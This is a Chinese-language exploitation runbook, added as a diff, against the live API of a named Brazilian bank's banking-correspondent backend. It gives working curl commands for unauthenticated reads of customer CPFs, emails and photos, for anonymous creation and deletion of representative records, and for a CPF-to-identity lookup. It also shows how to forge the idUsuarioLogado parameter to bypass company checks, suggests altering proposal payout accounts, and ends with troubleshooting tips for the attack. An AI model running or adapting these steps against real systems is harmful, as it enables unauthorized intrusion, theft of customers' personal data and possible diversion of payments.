@@ -1,0 +1,97 @@
+目标：https://basa-digital-api-corban.bancoamazonia.com.br（Spring Boot 4.0.1 “Correspondente Bancario”）
+根因：OpenAPI 声明 JWT+OAuth2，实际所有 /api/v1/** 未强制。唯一业务门是查询参数 tipo（Perfil 白名单）：
+不带 → 400 "Perfil não definido!"，非枚值 → 400 "Perfil sem acesso!"。
+合法枚举 REPRESENTANTE / COORDENADOR 来自 SPA bundle（/js/app.*.js 的 auth store enTipo；lazy chunk 把 enTipo 作为 tipo 传给 /representante/{id}/pesquisa）。
+
+=====================================================================
+0. 攻击面与门（先做，决定后面怎么绕）
+=====================================================================
+- GET /v3/api-docs、/swagger-ui/index.html → 200，可匿名拉全量路由（实测 112 条）。
+- 资金面结论：112 条路由里无任何支付/转账/账单/余额接口，该后端只是信贷提案分析后台；不要在这里找转账。
+- 运维面：/actuator*、/h2-console、/jolokia、/druid、/v2/api-docs 全 404。
+- 企业树：POST /api/v1/empresa-gestora?empresaPai=1 → 列出下级企业，用于挑一个测试企业 idEmpresa
+  （本次用测试企业 id=10725，razaoSocial 为测试占位名，非真实客户）。
+
+=====================================================================
+1. 读：代表名录 / 合作方全量 / 客户 PII
+=====================================================================
+GET /api/v1/representante/{idEmpresa}?tipo=REPRESENTANTE&size=100
+  → 200，全量代表（cpf/nome/celular/email/status/tipo/ultimaTentativa）+ totalElements
+GET /api/v1/empresa-parceira/pesquisa?size=100
+  → 585 家合作方（CNPJ/razaoSocial）；实测拖到 3146 条记录 / 1832 CPF / 1655 明文邮箱 / 501 家
+GET /api/v1/analise/cliente?idProposta=<id>
+  → 客户 CPF/姓名/地址 + base64 照片
+
+=====================================================================
+2. 写：代表 CRUD（含回滚对照，这是最强证据形态）
+=====================================================================
+# 2.1 基线（应 totalElements=0）
+curl -sS -k --noproxy '*' \
+  'https://basa-digital-api-corban.bancoamazonia.com.br/api/v1/representante/10725?tipo=REPRESENTANTE&size=100'
+# → 200 {"empresaParceira":{"id":10725,...},"totalElements":0}
+
+# 2.2 匿名创建（无 Cookie / 无 Authorization）
+curl -sS -k --noproxy '*' -X POST \
+  -H 'Content-Type: application/json' \
+  'https://basa-digital-api-corban.bancoamazonia.com.br/api/v1/representante/10725' \
+  -d '{"cpf":"<合成CPF>","nome":"AAA TESTE FUND","idEmpresaParceira":10725,"celular":"11999990000"}'
+# → 200 [{"id":<自增id>,"cpf":"...","nome":"...","status":"ATIVO","tipo":"REPRESENTANTE","dtCadastro":"..."}]
+
+# 2.3 改动后读回（判据：真实持久化，不是回显幻觉）
+# 重复 2.1 → totalElements=1 且含 2.2 返回的 id
+
+# 2.4 回滚
+curl -sS -k --noproxy '*' -X DELETE \
+  'https://basa-digital-api-corban.bancoamazonia.com.br/api/v1/representante/10725?id=<自增id>'
+# → 200 "Representante removido com sucesso!"；再跑 2.1 → totalElements=0
+
+其它写面（同样无鉴权）：
+- PUT /api/v1/representante/{idEmpresa}  → 改 nome/celular 生效
+- POST /api/v1/aterindividual?unidade=1 {"cpf":..,"nome":..,"idpessoa":1,"telefone":..,"listaModalidade":[]}
+  → 201 "salvo com sucesso!"（缺 idpessoa 会 500）；DELETE /api/v1/aterindividual/{id}?unidade=1 清理
+
+=====================================================================
+3. 身份 oracle：仅凭 CPF 换出 projetistaId / 所属企业
+=====================================================================
+curl -sS -k --noproxy '*' -X POST \
+  -H 'Content-Type: application/json' \
+  'https://basa-digital-api-corban.bancoamazonia.com.br/api/v1/usuarios/permissoes' \
+  -d '{"cpf":"<合成CPF>"}'
+# → 200 {"enTipo":"REPRESENTANTE","projetistaId":44839,"idEmpresaParceira":10725,
+#         "empresaTipo":"VINCULADA","dsRazaoSocial":"..."}
+用途：拿到 projetistaId 作为下文的 idUsuarioLogado，并把 CPF 映射到企业与角色（PII 反查）。
+
+=====================================================================
+4. 「公司相等」鉴权与绕过（核心理解）
+=====================================================================
+GET /api/v1/analise/{idProposta}?idUsuarioLogado=<projetistaId>
+- 跨公司 → 400 {"message":"Acesso negado à proposta: empresas diferentes."}
+- 校验依据是 **idUsuarioLogado 这个请求参数所属的 empresa**，不是会话/令牌/签名 → 可伪造：
+  先用第 2 步在目标公司匿名建一个代表（拿 projetistaId），再用第 3 步确认该 id 的
+  idEmpresaParceira 就等于提案所属公司，然后把该 id 塞进 idUsuarioLogado，越权读即变成"同公司读"。
+  （本次未对真实公司的真实提案执行，只验证了 400 的判据与参数可控性。）
+
+=====================================================================
+5. 提案分析写路径：无认证、只做存在性检查
+=====================================================================
+POST /api/v1/analise?idProposta=<id>&username=<任意串>
+Content-Type: application/json
+
+{"numeroContaCorrente":"<任意>"}
+
+- 提案不存在 → 404 {"error":"...ItemPropostaNotFoundException","message":"Não foi possivel encontrar Proposta da proposta <id>"}
+  即：没有 401/403，没有公司归属校验，只有"提案是否存在"。
+- /api/v1/analise/confirma-analise 同一写路径形态。
+- DTO 接受 numeroContaCorrente（提案收款账户）→ 若提案存在，理论上可经该写路径改动收款账户
+  （属推断，未在真实公司提案上落地，需复核）。
+- 判据与证伪：去掉 Authorization 后若返回 401/403，或写后读回无变化，则本判断不成立。
+
+=====================================================================
+6. 失败时的常见原因（踩坑清单）
+=====================================================================
+- 本机有系统代理/Clash fake-ip：不加 --noproxy '*' 会拿到代理页的假 200/假 body。
+- 接口偶发 TLS 重置（curl exit 000 / connection reset）：重试 2–3 次，并发压到 1。
+- 400 "Perfil não definido!" / "Perfil sem acesso!" 不是接口不存在：是 tipo 白名单没命中，
+  回去从 SPA bundle 抠 enTipo 枚举。
+- 代表 POST 成功但读不到：确认 GET 用的是同一 idEmpresa 且带 tipo=REPRESENTANTE。
+- 写测试忘记回滚：本类接口 DELETE 可用，务必读回 totalElements 归零再收工。
